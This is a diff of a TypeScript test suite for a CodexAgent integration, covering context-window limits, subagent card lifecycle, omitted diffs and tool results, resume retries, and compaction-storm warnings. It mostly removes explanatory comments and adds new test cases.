@@ -33604,8 +35001,6 @@ describe('CodexAgent context window reporting', () => {
     await handle.close();
   });
 
-  // host 返回 null 覆盖了所有「不该收敛」的情形:目录未覆盖、只有派生兜底值(自定义 provider
-  // 的 200K 占位 / codex model/list 的 272K)、provider 归属有歧义、host 未注入解析器。
   it('host 没有给出已核实上限时不收敛,直接采信上报值', async () => {
     expect(
       await reportedContextWindow(
@@ -33643,7 +35038,7 @@ describe('CodexAgent context window reporting', () => {
     const handlers = subscribeCalls[0]?.[1];
     if (!handlers) throw new Error('expected thread handlers');
 
-    live = 372_000; // 模拟 refreshCatalogDerivedModels 之后的目录
+    live = 372_000;
 
     handlers.turnStarted?.({ threadId: 'start-thread-id', turn: { id: 'turn-1' } } as never);
     pushUsage(handlers, 'turn-1', 1_000_000);
@@ -33652,8 +35047,6 @@ describe('CodexAgent context window reporting', () => {
     await handle.close();
   });
 
-  // 会话实际路由的 provider 必须传给 host —— 同一个无前缀 id 可能同时来自订阅直连与网关,
-  // 只有按 providerId 才能取到该路由声明的上限(否则这个常见配置下收敛会整个失效)。
   it('缺失 native 窗口时按 providerId 解析目录兜底', async () => {
     const seen: Array<string | null | undefined> = [];
     const agent = agentWithVerified((providerId, modelId) => {
@@ -33681,15 +35074,11 @@ describe('CodexAgent context window reporting', () => {
     await handle.close();
   });
 
-  // daemon 重启后 turn/start 报 "thread not found" 会走 thread/resume + 重投; 若会话是用
-  // 'gpt-5' 哨兵启动的, resume 会把它解析成具体路由模型并重写 turnParams.model。快照必须
-  // 跟着改写走 —— 否则重投 turn 的用量按 'gpt-5' 去问 host(拿不到上限), 无法取得兜底。
   it('daemon 恢复重写模型后刷新 turn 模型快照', async () => {
     const agent = agentWithWindows({ [GATEWAY_MODEL]: 372_000 });
     let turnStartCount = 0;
     const host = installFakeHost(agent, (method) => {
       if (method === Method.ThreadStart) {
-        // 保留哨兵: 让 mutableModel 停在 'gpt-5', 复现 resume 解析具体模型的前提。
         return { thread: { id: 'start-thread-id' }, model: 'gpt-5', modelProvider: 'openai', cwd: '/repo' };
       }
       if (method === Method.TurnStart) {
@@ -33723,9 +35112,6 @@ describe('CodexAgent context window reporting', () => {
     await handle.close();
   });
 
-  // server 会把请求的 model id 规范化后经 thread/settings/updated 回带(实测 `gpt-5.4` →
-  // `gpt-5.4-codex`),那个 wire 变体在产品目录里不存在。窗口上限按目录条目精确查,所以
-  // 快照必须用**目录 id**而不是 wire 值 —— 否则规范化之后就再也查不到、丢失兜底。
   it('server 规范化 model id 后仍按目录 id 解析上限', async () => {
     const asked: string[] = [];
     const agent = agentWithVerified((_providerId, modelId) => {
@@ -33741,18 +35127,16 @@ describe('CodexAgent context window reporting', () => {
     const handlers = host.getThreadHandlers();
     if (!handlers) throw new Error('expected thread handlers');
 
-    // server 回带权威快照,把 id 规范成 wire 变体(目录里没有这个 id)。
     handlers.threadSettingsUpdated?.({
       threadId: 'start-thread-id',
       threadSettings: { serviceTier: null, model: 'gpt-5.4-codex', effort: 'high' },
     } as never);
-    expect(handle.model).toBe('gpt-5.4-codex'); // wire 值确实被对齐了
+    expect(handle.model).toBe('gpt-5.4-codex');
 
     await handle.send({ type: 'user', content: 'go' });
     handlers.turnStarted?.({ threadId: 'start-thread-id', turn: { id: 'turn-1' } } as never);
     pushUsage(handlers, 'turn-1', null);
 
-    // 缺失窗口时仍按目录 id 兜底,而不是拿 wire 变体去查(那会查不到 → 无法取得兜底)。
     expect(handle.getUsageSnapshot().contextWindow).toBe(272_000);
     expect(asked).toContain('gpt-5.4');
     expect(asked).not.toContain('gpt-5.4-codex');
@@ -33760,9 +35144,6 @@ describe('CodexAgent context window reporting', () => {
     await handle.close();
   });
 
-  // idle 会话可以热切 provider:host 的 applyRuntimeSetModelChange 带着 { providerId } 调
-  // setModel。窗口上限按 (provider, model) 解析,只更新 model 会让下一 turn 拿新模型去问
-  // **旧路由** —— 那既可能取到错误上限,也可能整个取不到。
   it('setModel 带来的 provider 切换要跟着进下一 turn 的归属', async () => {
     const seen: Array<[string | null | undefined, string]> = [];
     const agent = agentWithVerified((providerId, modelId) => {
@@ -33786,7 +35167,6 @@ describe('CodexAgent context window reporting', () => {
     pushUsage(handlers, 'turn-1', null);
     expect(handle.getUsageSnapshot().contextWindow).toBe(372_000);
 
-    // 同一个 model id 换到另一条路由(真实上限不同)。
     if (!handle.setModel) throw new Error('expected setModel support');
     await handle.setModel('gpt-5.6-sol', { providerId: 'other' } as never);
 
@@ -33799,8 +35179,6 @@ describe('CodexAgent context window reporting', () => {
     await handle.close();
   });
 
-  // setModel 文档写「下一 turn 才生效」,但 mutableModel 是**即时**改的。活跃 turn 仍在
-  // 产出 usage 时切模型,不能拿下一个模型的上限去收敛这一 turn。
   it('活跃 turn 的用量按该 turn 的模型归属,不受中途 setModel 影响', async () => {
     const agent = agentWithWindows({ [GATEWAY_MODEL]: 372_000, [WIDE_MODEL]: 1_000_000 });
     const host = installTurnCapableHost(agent);
@@ -33812,20 +35190,15 @@ describe('CodexAgent context window reporting', () => {
     const handlers = host.getThreadHandlers();
     if (!handlers) throw new Error('expected thread handlers');
 
-    // 真实走一次 send,让 turnParams 带着 372K 的模型发出去
     await handle.send({ type: 'user', content: 'go' });
     handlers.turnStarted?.({ threadId: 'start-thread-id', turn: { id: 'turn-1' } } as never);
 
-    // turn 还在飞时切到 1M 的模型。显式断言能力存在 —— 用 `?.()` 静默跳过会让这条
-    // 用例在 setModel 消失后依然"通过",反而掩盖回归。
     if (!handle.setModel) throw new Error('expected setModel support');
     await handle.setModel(WIDE_MODEL);
 
-    // 这条 usage 属于仍在产出的 372K turn,缺失窗口时必须按该 turn 的 372K 兜底
     pushUsage(handlers, 'turn-1', null);
     expect(handle.getUsageSnapshot().contextWindow).toBe(372_000);
 
-    // 下一 turn 才轮到新模型:它的 1M 上限不再被旧模型压住
     await handle.send({ type: 'user', content: 'again' });
     handlers.turnStarted?.({ threadId: 'start-thread-id', turn: { id: 'turn-2' } } as never);
     pushUsage(handlers, 'turn-2', null);
@@ -33835,10 +35208,6 @@ describe('CodexAgent context window reporting', () => {
   });
 
   it('registers the subagent spawn mapping on item/updated, not just started/completed', async () => {
-    // V1 的 spawn 是长跑 item(started → updated* → completed)。started 那帧若没到我们手里
-    // (turn 缓冲、stale turn 丢弃、上游省略),原实现要等到 completed 才建立映射 —— 期间子线程
-    // 的 item / token / 终态全被缓冲,卡片在整个运行期没有实时数据,最后才一次性补上。那正是本
-    // PR 要解决的问题本身(review)。这里**只发 updated**,不发 started。
     const agent = new CodexAgent(createDeps());
     const host = installFakeHost(agent);
     const handle = await agent.startSession({
@@ -33857,7 +35226,6 @@ describe('CodexAgent context window reporting', () => {
     }
     handlers.turnStarted?.({ threadId: 'start-thread-id', turn: { id: 'turn-sa' } });
 
-    // 跳过 started,直接发 updated —— 映射必须在这一帧就建立。
     handlers.itemUpdated({
       threadId: 'start-thread-id',
       turnId: 'turn-sa',
@@ -33872,7 +35240,6 @@ describe('CodexAgent context window reporting', () => {
       },
     });
 
-    // 映射已就位 → 子线程的实时事件应当当场路由成卡片更新,而不是被缓冲到 completed。
     handlers.descendantThreadStarted({
       thread: {
         id: 'child-thread-1',
@@ -33903,7 +35270,6 @@ describe('CodexAgent context window reporting', () => {
         model?: string;
         usage?: { totalTokens?: number; toolUses?: number };
       });
-    // 运行期就能看到真实聚合(工具数与 token),不是等 completed 才补。
     expect(updates.some((u) => u.taskId === 'spawn-item-1')).toBe(true);
     const last = updates.filter((u) => u.taskId === 'spawn-item-1').at(-1);
     expect(last?.usage?.toolUses).toBe(1);
@@ -34098,6 +35464,104 @@ describe('CodexAgent context window reporting', () => {
     expect((lastDiff?.data as { diff: string }).diff).toContain('root.txt');
     expect((lastDiff?.data as { diff: string }).diff).toContain('child.txt');
     expect((lastDiff?.data as { diff: string }).diff).toContain('grandchild.txt');
+
+    await handle.close();
+  });
+
+  it('publishes an omitted turn diff while any thread snapshot was dropped as oversized', async () => {
+    const agent = new CodexAgent(createDeps());
+    const host = installFakeHost(agent);
+    const handle = await agent.startSession({
+      sessionId: 'session-oversized-diff',
+      model: 'gpt-5.4',
+      workingDir: '/repo',
+    });
+    const events: AgentEvent[] = [];
+    void (async () => {
+      for await (const event of handle.events()) events.push(event);
+    })();
+    const handlers = host.getThreadHandlers();
+    if (!handlers?.descendantThreadStarted || !handlers.descendantNotification) {
+      throw new Error('expected descendant handlers');
+    }
+    const lastDiff = () => events.filter((event) => event.type === 'turn_diff').at(-1)?.data as
+      | { diff?: string; omitted?: string }
+      | undefined;
+    const rootDiff = 'diff --git a/root.txt b/root.txt\n--- a/root.txt\n+++ b/root.txt\n@@ -1 +1 @@\n-old\n+root\n';
+    const childDiff = 'diff --git a/child.txt b/child.txt\n--- a/child.txt\n+++ b/child.txt\n@@ -1 +1 @@\n-old\n+child\n';
+
+    handlers.turnStarted?.({ threadId: 'start-thread-id', turn: { id: 'turn-oversized' } });
+    handlers.descendantThreadStarted({
+      thread: { id: 'child-oversized-thread', parentThreadId: 'start-thread-id' },
+    });
+    handlers.descendantNotification('child-oversized-thread', 'turn/diff/updated', {
+      threadId: 'child-oversized-thread',
+      turnId: 'child-turn',
+      diff: '',
+      cindyOmitted: 'oversized',
+    });
+    handlers.turnDiffUpdated?.({ threadId: 'start-thread-id', turnId: 'turn-oversized', diff: rootDiff });
+
+    await vi.waitFor(() => expect(lastDiff()).toMatchObject({ diff: '', omitted: 'oversized' }));
+
+    handlers.descendantNotification('child-oversized-thread', 'turn/diff/updated', {
+      threadId: 'child-oversized-thread',
+      turnId: 'child-turn',
+      diff: childDiff,
+    });
+
+    await vi.waitFor(() => {
+      const last = lastDiff();
+      expect(last?.omitted).toBeUndefined();
+      expect(last?.diff).toContain('+root');
+      expect(last?.diff).toContain('+child');
+    });
+
+    await handle.close();
+  });
+
+  it('closes a started tool whose completion was dropped at the line limit without inventing cards', async () => {
+    const agent = new CodexAgent(createDeps());
+    const host = installFakeHost(agent);
+    const handle = await agent.startSession({
+      sessionId: 'session-omitted-tool',
+      model: 'gpt-5.4',
+      workingDir: '/repo',
+    });
+    const events: AgentEvent[] = [];
+    void (async () => {
+      for await (const event of handle.events()) events.push(event);
+    })();
+    const handlers = host.getThreadHandlers();
+    if (!handlers?.itemStarted || !handlers.itemOmitted) throw new Error('expected item handlers');
+    const closes = (id: string) => events.some((event) =>
+      event.type === 'tool_result'
+      && ((event.data as { toolUseIds?: string[] }).toolUseIds ?? []).includes(id));
+
+    handlers.turnStarted?.({ threadId: 'start-thread-id', turn: { id: 'turn-omitted-tool' } });
+    handlers.itemStarted({
+      threadId: 'start-thread-id',
+      turnId: 'turn-omitted-tool',
+      item: { id: 'cmd-1', type: 'commandExecution', command: 'cat big.log', cwd: '/repo', status: 'inProgress' },
+    } as never);
+    await vi.waitFor(() => expect(events.some((event) =>
+      event.type === 'tool_use' && (event.data as { toolUseId?: string }).toolUseId === 'cmd-1')).toBe(true));
+
+    handlers.itemOmitted({
+      threadId: 'start-thread-id',
+      turnId: 'turn-omitted-tool',
+      phase: 'completed',
+      item: { id: 'cmd-1', type: 'commandExecution' },
+    });
+    handlers.itemOmitted({
+      threadId: 'start-thread-id',
+      turnId: 'turn-omitted-tool',
+      phase: 'completed',
+      item: { id: 'patch-1', type: 'fileChange' },
+    });
+
+    await vi.waitFor(() => expect(closes('cmd-1')).toBe(true));
+    expect(events.filter((event) => JSON.stringify(event.data ?? null).includes('"patch-1"'))).toEqual([]);
 
     await handle.close();
   });
@@ -34691,10 +36155,6 @@ describe('CodexAgent context window reporting', () => {
   });
 
   it('completes the subagent card without any thread/started (codex 0.145 real behavior)', async () => {
-    // 生产实测(2026-08-04):0.145 只在显式 thread/start / fork RPC 时发
-    // thread/started,spawn 出的子线程从来不发。血缘必须在识别 spawn item 的那一刻
-    // 主动向 host 登记,子线程的实时用量与终态才路由得进来 —— 否则卡片停在 spawn
-    // 时的 running 帧,无用量、永不收口。
     const observedSubagentIdentities: Record<string, { model: string }> = {};
     const agent = new CodexAgent(createDeps());
     const host = installFakeHost(agent, undefined, { observedSubagentIdentities });
@@ -34714,7 +36174,6 @@ describe('CodexAgent context window reporting', () => {
     }
     handlers.turnStarted?.({ threadId: 'start-thread-id', turn: { id: 'turn-v2' } });
 
-    // V2 spawn:瞬时 subAgentActivity。识别即应向 host 登记血缘。
     handlers.itemStarted({
       threadId: 'start-thread-id',
       turnId: 'turn-v2',
@@ -34732,20 +36191,17 @@ describe('CodexAgent context window reporting', () => {
         .filter((event) => event.type === 'agent_task_update')
         .map((event) => event.data as { taskId?: string; status?: string; model?: string })
         .filter((update) => update.taskId === 'spawn-v2-1');
-      // spawn item 没有子线程实际模型时不要拿父模型冒充；proxy 观测到请求后再补。
       expect(spawned).toEqual([
         expect.not.objectContaining({ model: expect.anything() }),
       ]);
     });
 
-    // 子线程全程只有 item / tokenUsage / turn 通知(0.145 真实形状),没有 thread/started。
     observedSubagentIdentities['child-thread-v2'] = { model: 'gpt-5.4' };
     handlers.descendantNotification('child-thread-v2', 'item/completed', {
       threadId: 'child-thread-v2',
       turnId: 'child-turn-v2',
       item: { id: 'child-tool-v2', type: 'commandExecution' },
     });
-    // 嵌套 spawn 只出现在子线程自己的流里 —— 必须也从 item 建立孙线程路由。
     handlers.descendantNotification('child-thread-v2', 'item/started', {
       threadId: 'child-thread-v2',
       turnId: 'child-turn-v2',
@@ -34781,7 +36237,6 @@ describe('CodexAgent context window reporting', () => {
         })
         .filter((u) => u.taskId === 'spawn-v2-1');
       const last = updates.at(-1);
-      // 子线程 + 孙线程全部收口 → 卡片终态 completed,并带聚合用量。
       expect(last?.status).toBe('completed');
       expect(last?.usage?.toolUses).toBe(1);
       expect(last?.usage?.totalTokens).toBe(1_000);
@@ -34820,9 +36275,6 @@ describe('CodexAgent context window reporting', () => {
       },
     });
 
-    // V1 can report a failed nested spawn with receiver ids even though no
-    // receiver thread was actually started. It must be latched as failed, not
-    // attached as a running descendant that blocks the ancestor card forever.
     handlers.descendantNotification('child-thread', 'item/completed', {
       threadId: 'child-thread',
       turnId: 'turn-child',
@@ -34841,7 +36293,6 @@ describe('CodexAgent context window reporting', () => {
       'child-thread',
     );
 
-    // Even a late lifecycle event cannot reopen the failed nested spawn.
     handlers.descendantNotification('phantom-grandchild', 'turn/started', {
       threadId: 'phantom-grandchild',
       turn: { id: 'turn-phantom' },
@@ -34905,9 +36356,6 @@ describe('CodexAgent context window reporting', () => {
       expect(last?.status).toBe('completed');
     });
 
-    // App-server may deliver the spawning item's completed frame after the
-    // parent turn terminal. It remains authoritative for 0.145 lineage even
-    // though late tool provenance for the parent turn stays blocked.
     handlers.descendantNotification('child-thread-late-nested', 'item/completed', {
       threadId: 'child-thread-late-nested',
       turnId: 'child-turn-late-nested',
@@ -34960,10 +36408,6 @@ describe('CodexAgent context window reporting', () => {
   });
 
   it('closes out running subagent cards when the transport dies (app-server crash / IO disconnect)', async () => {
-    // 普通 transport 断连(app-server 崩溃 / stdio 断开)会作废订阅:后代通知**永远不会再到**,
-    // 而 tracker 的终态只由后代 turn/completed 写入。原来这条路径只广播 error 并清主线程缓存,
-    // 子代理卡就停在最后一帧 running —— 进程早死了,界面还在原地转圈(review)。close() 与
-    // cleanup-failure 已复用同一套终态快照 + 清 tracker,这里补的是断连入口。
     const agent = new CodexAgent(createDeps());
     const host = installFakeHost(agent);
     const handle = await agent.startSession({
@@ -35022,7 +36466,6 @@ describe('CodexAgent context window reporting', () => {
       expect(cardFrames().at(-1)?.status).toBe('running');
     });
 
-    // app-server 崩了:willRetry=false + scope=transport,turnId 为空(server 已经说不出是哪个 turn)。
     handlers.error?.({
       threadId: 'start-thread-id',
       turnId: '',
@@ -35034,14 +36477,11 @@ describe('CodexAgent context window reporting', () => {
     await vi.waitFor(() => {
       expect(cardFrames().at(-1)?.status).toBe('stopped');
     });
-    // 收口帧必须带上已聚合的真实用量,不能退化成空快照(否则用户看到「已停止 + 0 token」)。
     const terminal = cardFrames().at(-1);
     expect(terminal?.usage?.toolUses).toBe(1);
     expect(terminal?.usage?.totalTokens).toBe(1_234);
 
     const afterTerminal = cardFrames().length;
-    // tracker 与 lineage 都已清:再来一次断连不重复投递终态;迟到的后代通知也不能让这张卡
-    // 复活回 running 继续转圈(断连后子线程 id 已无归属,通知只会落进缓冲区自然淘汰)。
     handlers.error?.({
       threadId: 'start-thread-id',
       turnId: '',
@@ -35061,7 +36501,6 @@ describe('CodexAgent context window reporting', () => {
     await flush();
     expect(cardFrames()).toHaveLength(afterTerminal);
 
-    // close() 走的是同一套 drain,清过之后必须幂等,不补第二帧终态。
     await handle.close();
     await flush();
     expect(cardFrames()).toHaveLength(afterTerminal);
@@ -35142,10 +36581,23 @@ describe('CodexAgent custom provider context window override', () => {
       }),
     );
     expect(params.model).toBe('gpt-5.6-sol');
-    // The host catalog carries this model's budget. Thread-global overrides
-    // would also overwrite the previous model during native downshift compaction.
     expect(params.config?.model_context_window).toBeUndefined();
     expect(params.config?.model_auto_compact_token_limit).toBeUndefined();
+    await handle.close();
+  });
+
+  it('rebuilds the local catalog when the same model and budget move to another connection', async () => {
+    const agent = new CodexAgent(createDeps({}, {
+      resolveCodexThreadContextWindow: () => 272_000,
+      needsCodexFastCatalog: providerId => providerId === 'cprov-openai',
+    }));
+    installFakeHost(agent);
+    const handle = await agent.startSession({
+      sessionId: 'connection-scoped-catalog', model: 'gpt-6.2-sol',
+      providerId: 'cprov-openai', workingDir: '/repo',
+    });
+    expect(await handle.requiresModelSwitchRebuild?.('gpt-6.2-sol', { providerId: 'cprov-openai' })).toBe(false);
+    expect(await handle.requiresModelSwitchRebuild?.('gpt-6.2-sol', { providerId: 'cprov-relay' })).toBe(true);
     await handle.close();
   });
 
@@ -35249,6 +36701,53 @@ describe('CodexAgent custom provider context window override', () => {
     await agent.dispose();
   });
 
+  it.each(['recovered', 'second timeout', 'exit unconfirmed'])('bounds local resume recovery: %s', async outcome => {
+    const stallTwice = outcome === 'second timeout';
+    const exitUnconfirmed = outcome === 'exit unconfirmed';
+    const threadId = 'aaaaaaaa-bbbb-cccc-dddd-eeeeeeeeeeee';
+    const resumes: unknown[] = [];
+    let previous: InstanceType<typeof MockCodexTransport> | undefined;
+    MockCodexTransport.onCreate = transport => {
+      if (previous) expect(previous.closed).toBe(true);
+      previous = transport;
+      const write = transport.writeLine.bind(transport);
+      vi.spyOn(transport, 'writeLine').mockImplementation(async line => {
+        const request = JSON.parse(line);
+        if (request.method === Method.ThreadResume) {
+          resumes.push(request.params.threadId);
+          if (resumes.length === 1 || stallTwice) return;
+          transport.setMockResponse(Method.ThreadResume, {
+            result: { thread: { id: threadId }, model: 'gpt-5.4', modelProvider: 'openai' },
+          });
+        }
+        await write(line);
+      });
+    };
+    const agent = new CodexAgent(createDeps({}, { isolateCodexAccountSessions: true }));
+    vi.useFakeTimers();
+    try {
+      const start = agent.startSession({
+        sessionId: 'local-resume-retry', model: 'gpt-5.4', workingDir: '/repo', resumeSessionId: threadId,
+      });
+      if (exitUnconfirmed) MockCodexTransport.closeError = new Error('exit unconfirmed');
+      const result = outcome === 'recovered' ? start.then(h => h.close())
+        : expect(start).rejects.toThrow(exitUnconfirmed ? 'exit unconfirmed' : 'thread/resume timed out');
+      await vi.waitFor(() => expect(resumes).toHaveLength(1));
+      await vi.advanceTimersByTimeAsync(60_000);
+      if (!exitUnconfirmed) await vi.waitFor(() => expect(resumes).toHaveLength(2));
+      if (stallTwice) await vi.advanceTimersByTimeAsync(60_000);
+      await result;
+      expect(resumes).toEqual(exitUnconfirmed ? [threadId] : [threadId, threadId]);
+      expect(createdTransports).toHaveLength(resumes.length);
+      expect(createdTransports.flatMap(t => t.lines.map(line => JSON.parse(line).method)))
+        .not.toContain(Method.TurnStart);
+    } finally {
+      MockCodexTransport.closeError = null;
+      vi.useRealTimers();
+      await agent.dispose();
+    }
+  });
+
   it.each(['account', 'custom-context'])('reports confirmed %s host exit after initialize fails', async (kind) => {
     MockCodexTransport.onCreate = (transport) => {
       transport.setMockResponse(Method.Initialize, {
@@ -35297,13 +36796,22 @@ describe('CodexAgent custom provider context window override', () => {
       sessionId: 'failed-isolated-start', providerId: 'account-a', model: 'gpt-5.4', workingDir: '/repo',
     }).catch((error) => error);
     expect(failure).toBeInstanceOf(Error);
-    expect(failure).toBe(MockCodexTransport.closeError);
+    if (method === Method.ThreadStart) {
+      expect(failure).toBeInstanceOf(AgentStartupCleanupPendingError);
+      expect(failure.message).toBe(MockCodexTransport.closeError?.message);
+    } else expect(failure).toBe(MockCodexTransport.closeError);
     expect(failure).not.toBeInstanceOf(AgentStartupStoppedError);
     expect((agent as unknown as { retiringHosts: Map<string, unknown> }).retiringHosts.size).toBe(1);
     MockCodexTransport.closeError = null;
+    if (method === Method.ThreadStart) {
+      await failure.retryCleanup();
+      await failure.whenStopped;
+      expect(createdTransports[0]?.closed).toBe(true);
+    }
     await agent.dispose();
     expect(createdTransports[0]?.closed).toBe(true);
     expect((agent as unknown as { retiringHosts: Map<string, unknown> }).retiringHosts.size).toBe(0);
+    if (method === Method.ThreadStart) await failure.whenStopped;
   });
 
   it('releases the failed account startup without interrupting another live host', async () => {
@@ -35446,12 +36954,8 @@ describe('CodexAgent custom provider context window override', () => {
 });
 
 describe('CodexAgent compaction storm escalation', () => {
-  /**
-   * 复刻 rollout 019fcd52 (2026-08-04) 的故障:会话中途切模型后 codex 按旧模型窗口
-   * 反复压缩,每次压完水位纹丝不动。本仓修不了上游的窗口核算,但必须熔断并让用户看见。
-   */
   function installStormHost(agent: CodexAgent) {
-    usageTotal = 0; // 每个用例独立累加,避免跨用例污染 total
+    usageTotal = 0;
     let turnSeq = 0;
     return installFakeHost(agent, (method) => {
       if (method === Method.TurnStart) return { turn: { id: `turn-${++turnSeq}` } };
@@ -35481,7 +36985,6 @@ describe('CodexAgent compaction storm escalation', () => {
       threadId: 'start-thread-id',
       turnId,
       tokenUsage: {
-        // total 是累加值,与 last 不同量级 —— 不把两者设成相同,否则测不出字段映射。
         total: {
           totalTokens: usageTotal,
           inputTokens: usageTotal,
@@ -35489,17 +36992,11 @@ describe('CodexAgent compaction storm escalation', () => {
           outputTokens: 0,
         },
         last: { inputTokens, cachedInputTokens: 0, outputTokens: 0 },
-        // 上游的 bug:切模型后仍报旧模型的 258400。
         modelContextWindow: 258_400,
       },
     } as never);
   }
 
-  /**
-   * 一轮真实压缩:压缩前水位 → contextCompaction → 一条 0(codex 的压缩完成标记)
-   * → 压缩后水位。实测每轮都是这个形状(rollout 019fcd52),那条 0 必须照实喂 ——
-   * 少了它,测的就是一个现实里不存在的时序。
-   */
   function pushCompactionCycle(
     handlers: ThreadEventHandlers,
     turnId: string,
@@ -35517,7 +37014,6 @@ describe('CodexAgent compaction storm escalation', () => {
     pushUsageTokens(handlers, turnId, post);
   }
 
-  /** 实测风暴的前四轮 (pre, post):历史已压到底只剩 30k,总量却仍是 326k。 */
   const STORM_ROUNDS: ReadonlyArray<readonly [number, number]> = [
     [176_539, 326_503],
     [32_283, 325_868],
@@ -35525,7 +37021,6 @@ describe('CodexAgent compaction storm escalation', () => {
     [30_513, 327_909],
   ];
 
-  /** 健康的长 turn:每轮都把 ~200k 的历史压回 30k 上下(floor 之间不单调下降)。 */
   const HEALTHY_ROUNDS: ReadonlyArray<readonly [number, number]> = [
     [210_000, 30_000],
     [205_000, 31_000],
@@ -35534,13 +37029,11 @@ describe('CodexAgent compaction storm escalation', () => {
     [207_000, 30_500],
   ];
 
-  /** eventQueue 消费端是 async 迭代器,同步推完事件要让出两拍才收得到。 */
   const flushEvents = async (): Promise<void> => {
     await new Promise((resolve) => setTimeout(resolve, 0));
     await new Promise((resolve) => setTimeout(resolve, 0));
   };
 
-  /** 熔断有两条 reason(有无切模型证据),两条都要认。 */
   const STORM_REASONS = [
     'codex_compaction_not_converging',
     'codex_compaction_not_converging_model_switch',
@@ -35568,7 +37061,6 @@ describe('CodexAgent compaction storm escalation', () => {
     if (!handlers) throw new Error('expected thread handlers');
     handlers.turnStarted?.({ threadId: 'start-thread-id', turn: { id: 'turn-1' } } as never);
 
-    // 实测风暴序列:把 30k 的历史压完,总量仍是 326k。
     for (const [i, [pre, post]] of STORM_ROUNDS.entries()) {
       pushCompactionCycle(handlers, 'turn-1', i, pre, post);
     }
@@ -35600,7 +37092,6 @@ describe('CodexAgent compaction storm escalation', () => {
     if (!handlers) throw new Error('expected thread handlers');
     handlers.turnStarted?.({ threadId: 'start-thread-id', turn: { id: 'turn-1' } } as never);
 
-    // 健康长 turn:每轮都把大历史压回 floor,floor 之间不要求单调下降。
     for (const [i, [pre, post]] of HEALTHY_ROUNDS.entries()) {
       pushCompactionCycle(handlers, 'turn-1', i, pre, post);
     }
@@ -35613,15 +37104,9 @@ describe('CodexAgent compaction storm escalation', () => {
     await handle.close();
   });
 
-  /** 跑到熔断, 返回终态错误消息正文 (诊断文案由 modelSwitchRecord 决定)。 */
   async function stormTerminalAfterSwitches(
     sessionId: string,
     switches: readonly string[],
-    /**
-     * server 把请求 id 规范化后的 wire 变体(如 'model-a-codex')。推一条
-     * thread/settings/updated 让 mutableModel 变成它 —— mutableCatalogModel 按设计
-     * 保持目录 id 不动。真实环境里 codex 就是这么干的,不模拟就测不到口径混用。
-     */
     normalizedWireModel?: string,
   ): Promise<{ message: string; reason: string }> {
     const agent = new CodexAgent(createDeps());
@@ -35653,11 +37138,6 @@ describe('CodexAgent compaction storm escalation', () => {
     return terminal!.data as { message: string; reason: string };
   }
 
-  // 回归 (Codex review, 2026-08-05): server 会把请求 id 规范化成只在 wire 上存在的
-  // 变体('model-a' → 'model-a-codex'), 而 threadSettingsUpdated 刻意只更新
-  // mutableModel、不动 mutableCatalogModel。切换记录若拿 mutableModel 当基准, A→B→A
-  // 时 'model-a' !== 'model-a-codex' 会导致记录清不掉 —— 熔断文案继续声称切换过模型,
-  // 还让用户"切回 model-a-codex"这个选择器里根本不存在的 id。
   it('server 规范化 wire id 后, A→B→A 仍能正确清除记录', async () => {
     const { message, reason } = await stormTerminalAfterSwitches(
       'session-storm-aba-wire',
@@ -35666,7 +37146,6 @@ describe('CodexAgent compaction storm escalation', () => {
     );
     expect(reason).toBe('codex_compaction_not_converging');
     expect(message).not.toContain('switched model');
-    // 尤其不能把 wire 变体透给用户 —— 它不在模型选择器里。
     expect(message).not.toContain('model-a-codex');
   });
 
@@ -35679,13 +37158,9 @@ describe('CodexAgent compaction storm escalation', () => {
     expect(reason).toBe('codex_compaction_not_converging_model_switch');
     expect(message).toContain('switched model from "model-a" to "model-c"');
     expect(message).toContain('Switch back to "model-a"');
-    // wire 变体不得出现在给用户的文案里。
     expect(message).not.toContain('model-a-codex');
   });
 
-  // Codex review: A→B→A 原先会记成 {from:A,to:A}, 文案变成"从 A 切到 A, 请切回 A"。
-  // reason 也必须跟着退回通用那条 —— renderer 拿 reason 的本地化文案盖掉 message,
-  // 只把 message 改成不猜原因是没用的, 用户看到的仍是 reason 对应的那句。
   it('A→B→A 切回原模型后不点名模型, 且用通用 reason', async () => {
     const { message, reason } = await stormTerminalAfterSwitches(
       'session-storm-aba',
@@ -35693,11 +37168,10 @@ describe('CodexAgent compaction storm escalation', () => {
     );
     expect(reason).toBe('codex_compaction_not_converging');
     expect(message).not.toContain('switched model');
-    // 落到不猜原因的兜底文案。
-    expect(message).toContain('system prompt and tool definitions');
+    expect(message).toContain('The cause has not been determined');
+    expect(message).not.toMatch(/system prompt|tool definitions|[Ss]tart a new task/);
   });
 
-  // A→B→C: from 保持最初的 A(codex 一直按它算窗口), to 是最新的 C。
   it('A→B→C 保留最初来源与最新目标, 且用切模型专用 reason', async () => {
     const { message, reason } = await stormTerminalAfterSwitches(
       'session-storm-abc',
@@ -35710,12 +37184,6 @@ describe('CodexAgent compaction storm escalation', () => {
   });
 
   it('开着 Maker Memory 时同样熔断(改成无条件回调没打断 flush 路径)', async () => {
-    // 上面两条用例走的是默认的 makerMemory 关闭态 —— 那正是改动前的空洞:
-    // onCompactBoundary 只在 memoryFlushController 存在时注册, 关掉 Maker Memory
-    // 的用户连压缩边界都收不到。这条补另一侧: 开着 memory 时熔断照旧, memory flush
-    // 的通知语义没被无条件化改坏。
-    // 记 debug 日志确认真的走进了 memory 开启分支 —— stub 形状不对时代码会静默
-    // 退回 controller=null, 这条用例就会悄悄退化成上面那条的副本。
     const debugMessages: string[] = [];
     const spyLogger: Logger = {
       trace() {}, debug(msg: string) { debugMessages.push(msg); }, info() {},
@@ -35760,8 +37228,6 @@ describe('CodexAgent compaction storm escalation', () => {
 
 
 describe('Codex native model context overrides', () => {
-  // Host-owned conversations replace the ordinary budget catalog with a restricted
-  // tool catalog. Dropping their thread budget would silently restore native 272K.
   it('preserves the budget when a host-tools-only catalog replaces the context catalog', async () => {
     const agent = new CodexAgent(createDeps({}, {
       resolveCodexThreadContextWindow: () => 500_000,
@@ -35789,7 +37255,6 @@ describe('Codex native model context overrides', () => {
         provider === 'mygpt' && model === 'gpt-5.6-sol' ? 200_000 : null,
       resolveModelContextLimit: (provider, model) =>
         provider === 'mygpt' && model === 'gpt-5.6-sol' ? limit : null,
-      // Catalog metadata must not replace the native usage report.
       resolveVerifiedContextWindow: () => 1_050_000,
     }));
     let turnSeq = 0;
@@ -35823,7 +37288,6 @@ describe('Codex native model context overrides', () => {
     pushUsage('custom-budget-1', 95_000);
     expect(handle.getUsageSnapshot().contextWindow).toBe(95_000);
     limit = null;
-    // Changing settings while a turn runs must not change that turn's usage window.
     pushUsage('custom-budget-1', 95_000);
     expect(handle.getUsageSnapshot().contextWindow).toBe(95_000);
     host.getThreadHandlers()!.turnCompleted?.({
